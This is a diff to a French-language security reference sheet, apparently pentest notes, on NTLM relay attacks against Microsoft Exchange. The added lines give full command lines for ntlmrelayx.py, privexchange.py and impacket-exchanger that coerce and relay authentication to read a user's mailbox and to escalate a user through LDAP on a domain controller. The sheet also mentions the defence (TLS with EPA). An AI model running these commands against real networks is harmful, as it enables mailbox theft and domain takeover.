@@ -31,4 +31,7 @@ sections:
       - "Même liste de parades qu'ESC8, appliquée à Exchange : TLS + EPA partout."
   - titre: Outils
     points:
-      - "`ntlmrelayx.py -t https://exchange.domaine.lab/EWS/Exchange.asmx --no-smb-server`"
+
+      - "`ntlmrelayx.py -t https://exchange01.domaine.lab/EWS/Exchange.asmx --no-smb-server -smb2support` — relaie un utilisateur (mitm6, `printerbug.py`, lien WebDAV) vers EWS : accès à sa boîte ; `--keep-relaying` pour plusieurs sessions."
+      - "Déclenchement serveur : `privexchange.py -ah hote-attaquant.domaine.lab exchange01.domaine.lab -u utilisateur -d domaine.lab` — mais le compte machine d'Exchange vaut mieux relayé vers LDAP (`-t ldap://dc01.domaine.lab --escalate-user`, fiches PrivExchange et relais LDAP)."
+      - "Après un relais gardé (`-socks`), `impacket-exchanger` (Impacket) parle EWS avec la session relayée."
